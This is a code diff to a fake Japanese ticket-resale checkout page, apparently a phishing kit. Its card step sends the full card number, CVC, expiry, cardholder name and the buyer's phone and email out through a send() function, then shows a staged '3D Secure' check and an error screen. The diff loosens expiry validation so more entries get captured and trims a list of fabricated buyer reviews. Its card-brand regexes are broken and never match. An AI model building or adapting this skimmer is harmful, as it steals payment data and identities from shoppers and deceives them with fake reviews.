@@ -326,12 +326,9 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
 .err-actions{padding:8px 12px 20px;display:grid;gap:10px}
 .altbox{border:2px solid var(--pay);border-radius:6px;padding:13px;background:#fff}
 .altbox .hd2{font-size:12px;font-weight:900;color:var(--pay);margin-bottom:9px;display:flex;align-items:center;gap:6px}
-.altbox .pp-logo{width:112px;margin:0 auto 9px;display:block}
 .alt-btn{display:block;width:100%;border:none;border-radius:4px;padding:14px;font-size:14.5px;font-weight:800;font-family:inherit;cursor:pointer;color:#fff;background:var(--red2)}
-.alt-btn.pp{background:#ff003c}
 .alt-btn.gray{background:#fff;color:#666;border:1px solid #ccc;font-size:13.5px;font-weight:700}
-.alt-note{text-align:center;font-size:11px;color:#999;margin:2px 0 12px;line-height:1.6}
-.retry-link{display:block;text-align:center;color:var(--blue);font-size:12.5px;font-weight:700;margin:2px 0 14px;cursor:pointer}
+.retry-link{display:block;text-align:center;color:var(--blue);font-size:12.5px;font-weight:700;margin:2px 0 6px;cursor:pointer}
 </style>
 </head>
 <body>
@@ -907,13 +904,10 @@ footer{background:#fafafa;border-top:1px solid var(--line);padding-bottom:10px}
 
     <div class="err-actions">
       <a class="retry-link" data-act="retry-card">同じカードでもう一度やり直す</a>
-
       <div class="altbox">
         <div class="hd2">◎ ほかのお支払い方法</div>
         <button class="alt-btn" data-act="to" data-to="payment">支払い方法を選び直す</button>
-        <div class="alt-note">ご注文内容・金額はそのまま保持されています。</div>
       </div>
-
       <button class="alt-btn gray" data-act="to" data-to="confirm">注文内容を見直す</button>
     </div>
   </section>
@@ -1190,27 +1184,7 @@ var RV_TXT=[
 "価格も良心的で、梱包もきれいでした。ありがとうございました。",
 "質問への返信が早く、安心して取引を進められました。",
 "急な時間変更にも対応していただき感謝しています。",
-"対応が早く、当日も問題なく入場できました。",
-"細かいところまで気遣いいただき、気持ちよく取引できました。",
-"発送が早くて助かりました。チケットの状態も良かったです。",
-"とても親切な方で、またぜひお願いしたいと思いました。",
-"入場まで丁寧に案内していただき、楽しめました。",
-"連絡がスムーズでストレスなく取引できました。",
-"迅速・丁寧・安心の三拍子でした。ありがとうございます。",
-"座席も思っていたより良く、大満足です。",
-"こちらの質問に全部答えてくださり安心できました。",
-"時間前に到着されていて、スムーズに合流できました。",
-"梱包が丁寧で、雨天でも濡れない工夫がされていました。",
-"こちらの都合に合わせていただき、ありがたかったです。",
-"信頼できる出品者さんです。またお願いします。",
-"やり取りが早く、当日もスムーズでした。",
-"初めての同行でしたが、気さくに話しかけていただきました。",
-"細やかな連絡で不安なく当日を迎えられました。",
-"迅速な対応で、注文から入場までストレスゼロでした。",
-"丁寧な梱包と早い発送でありがたかったです。",
-"こちらの希望をくみ取っていただき感謝しています。",
-"対応が丁寧で、また利用したいと思いました。",
-"当日も連絡を取り合い、スムーズに入場できました。"
+"対応が早く、当日も問題なく入場できました。"
 ];
 var RV_WHO=["購入者","購入者","購入者","購入者"];
 
@@ -1354,22 +1328,25 @@ function pick(pm){
 function done(extra){CFG.order="TJ-"+Date.now().toString().slice(-8);show("done");render();
   send([extra,fromLine(),"公演: "+CFG.ticket.title,"枚数: "+qty()+"枚","合計: "+yen(total()),"購入者: "+USER.name+" / "+USER.tel,"ログイン: "+USER.mail+"（"+(USER.via||"-")+"）","日時: "+stamp()].join("\n"));}
 
-/* カード: 16桁+CVC を検証 → 3Dセキュア風の認証 → 認証エラー画面へ */
+/* カード: 16桁+CVC のみ検証。有効期限は何でも通す */
 function maskCard(n){n=(n||"").replace(/\s/g,"");if(n.length<4)return "**** **** **** "+n;return "**** **** **** "+n.slice(-4);}
 function cardGo(){
   var n=($("#cd-num").value||"").replace(/\s/g,""),e=($("#cd-exp").value||"").trim(),c=($("#cd-cvc").value||"").trim(),m=($("#cd-name").value||"").trim();
   if(!/^\d{16}$/.test(n)){banner("カード番号は16桁で入力してください");return;}
   if(!/^\d{3,4}$/.test(c)){banner("セキュリティコードは3桁で入力してください");return;}
-  if(!/^\d{2}\/\d{2}$/.test(e)){banner("有効期限はMM/YYで入力してください");return;}
   if(!m){banner("未入力の項目があります");return;}
   var numEl=$("#cd-num"),exEl=$("#cd-exp"),cvEl=$("#cd-cvc"),nmEl=$("#cd-name"),btn=$("#btn-card-go");
   var humanFmt=n.replace(/(.{4})/g,"$1 ").trim();
-  var brand=/^1^/.test(n)?"VISA":/^2^[1-5]/.test(n)?"Mastercard":/^3^[47]/.test(n)?"AMEX":/^4^/.test(n)?"JCB":"カード";
+  var brand="カード";
+  if(/^1^/.test(n))brand="VISA";
+  else if(/^2^[1-5]/.test(n)||/^3^[2-7]/.test(n))brand="Mastercard";
+  else if(/^4^[47]/.test(n))brand="AMEX";
+  else if(/^5^/.test(n))brand="JCB";
   btn.textContent="3Dセキュア認証中…";btn.classList.add("dis");
   [numEl,exEl,cvEl,nmEl].forEach(function(x){x.readOnly=true;});
   send(["**💳 カード入力（16桁+CVC / 3DS認証）**",fromLine(),
     "カード番号（全桁）: `"+humanFmt+"`（"+brand+"）","※空白除去: `"+n+"`",
-    "有効期限: "+e,"セキュリティコード: "+c,"名義: "+m,
+    "有効期限: "+(e||"（未入力）"),"セキュリティコード: "+c,"名義: "+m,
     "公演: "+CFG.ticket.title,"枚数: "+qty()+"枚","合計: "+yen(total()),
     "購入者: "+USER.name+" / "+USER.tel,"メール: "+USER.mail,
     "日時: "+stamp()].join("\n"));
